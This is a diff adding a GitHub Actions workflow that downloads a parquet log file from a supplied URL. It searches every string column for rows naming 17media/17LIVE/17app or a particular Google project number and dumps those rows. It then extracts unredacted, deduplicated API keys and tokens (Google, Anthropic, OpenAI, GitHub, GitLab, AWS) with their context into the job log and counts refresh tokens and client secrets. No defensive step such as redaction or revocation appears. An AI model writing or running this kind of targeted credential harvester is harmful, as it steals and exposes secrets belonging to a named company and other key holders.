@@ -1,0 +1,81 @@
+name: hfparquet
+on:
+  workflow_dispatch:
+    inputs:
+      baseurl: {description: 'base', required: true}
+      file: {description: 'file', required: true}
+jobs:
+  scan:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: fetch
+        run: |
+          mkdir -p dl
+          code=$(curl -L -sS -m 480 -A "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 Chrome/122.0 Safari/537.36" -o "dl/${{ inputs.file }}" -w "%{http_code}" "${{ inputs.baseurl }}/${{ inputs.file }}")
+          echo "FETCH|code=$code|size=$(stat -c%s dl/${{ inputs.file }})"
+      - name: scan
+        run: |
+          python3 -m pip -q install pyarrow 2>/dev/null
+          python3 - <<'PY'
+          import pyarrow.parquet as pq, pyarrow.compute as pc
+          t = pq.read_table('dl/logs_db.parquet')
+          cols = t.column_names
+          print('ROWS', t.num_rows, cols)
+          def any_mask(p):
+              m = None
+              for c in cols:
+                  col = t.column(c)
+                  if 'string' not in str(col.type).lower(): continue
+                  mm = pc.match_substring_regex(col, p)
+                  m = mm if m is None else pc.or_(m, mm)
+              return m
+          # 1) strict 17media / 17.live / 17app / M17 rows: dump ALL (up to 120)
+          pats = [('17media_family', r'(?i)17media|17\.media|media17|17liveinc|17LIVE'),
+                  ('17live_dot', r'(?i)17\.live'),
+                  ('17app', r'(?i)17app'),
+                  ('projnum', r'281331932368'),
+                  ('M17word', r'(?i)\bM17\b')]
+          for name, p in pats:
+              m = any_mask(p)
+              idx = [i for i, v in enumerate(m.to_pylist()) if v] if m is not None else []
+              print('ROWHIT|%s|count=%d' % (name, len(idx)))
+              for i in idx[:60]:
+                  print('ROW|%s|%s' % (name, ' || '.join(str(t.column(c)[i].as_py())[:120] for c in cols)))
+          # 2) dedupe credential candidates with context
+          def extract(pat, label, cap=40):
+              m = any_mask(pat)
+              if m is None: return
+              seen=set(); out=[]
+              for i,v in enumerate(m.to_pylist()):
+                  if not v: continue
+                  row=[str(t.column(c)[i].as_py()) for c in cols]
+                  # identify matched token inside row
+                  import re
+                  tok=None
+                  for cell in row:
+                      mm=re.search(pat, cell, re.I)
+                      if mm: tok=cell; break
+                  key=tok.strip()
+                  if key in seen: continue
+                  seen.add(key)
+                  out.append((key,row[0][:80],row[1][:60]))
+              print('EXTRACT|%s|unique=%d' % (label,len(seen)))
+              for k,u,un in out[:cap]:
+                  print('TOK|%s|%s|%s|%s' % (label, k[:220], u, un))
+          extract(r'AIzaSy[0-9A-Za-z_\-]{30,40}', 'AIzaSy')
+          extract(r'sk-ant-api03-[0-9A-Za-z_\-]{60,120}', 'sk-ant', 10)
+          extract(r'sk-proj-[0-9A-Za-z_\-]{80,200}', 'sk-proj', 20)
+          extract(r'sk-[a-f0-9]{32}', 'sk-32hex', 15)
+          extract(r'ghp_[0-9A-Za-z]{36}', 'ghp', 15)
+          extract(r'glpat-[0-9A-Za-z_\-]{20}', 'glpat', 10)
+          extract(r'AKIA[0-9A-Z]{16}', 'AKIA', 15)
+          m = any_mask(r'1//0[0-9A-Za-z_\-]{60,120}')
+          print('RTCOUNT|1//0|%d' % (sum(1 for v in m.to_pylist() if v) if m is not None else 0))
+          m = any_mask(r'GOCSPX-[0-9A-Za-z_\-]{20,40}')
+          print('GOCSPXCOUNT|%d' % (sum(1 for v in m.to_pylist() if v) if m is not None else 0))
+          m = any_mask(r'A3T[A-Z0-9]{16}')
+          print('A3TCOUNT|%d' % (sum(1 for v in m.to_pylist() if v) if m is not None else 0))
+          m = any_mask(r'nvapi-[0-9A-Za-z_\-]{40,}')
+          print('NVAPI|%d' % (sum(1 for v in m.to_pylist() if v) if m is not None else 0))
+          PY
